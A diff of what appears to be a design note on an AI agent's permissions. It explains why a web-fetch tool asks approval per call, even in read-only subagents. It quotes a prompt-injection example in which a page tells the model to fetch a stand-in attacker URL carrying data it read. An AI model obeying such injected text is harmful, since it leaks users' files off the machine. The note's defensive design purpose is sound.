@@ -209,7 +209,7 @@ nothing makes you.
 
 The fetch is a different act. `WebFetch` takes a URL chosen by the model, so a
 page that says "now fetch `https://attacker/?q=…`" is a network call with
-nothing in front of it, which is B2's last bullet and A10 in one move. It asks
+nothing in front of it, which is B2's last bullet and A01 in one move. It asks
 in every context, inside a read-only subagent too, because that subagent can
 still read the filesystem and a fetch is how what it read would leave the
 machine. And it asks per call rather than per domain, which is the one thing an
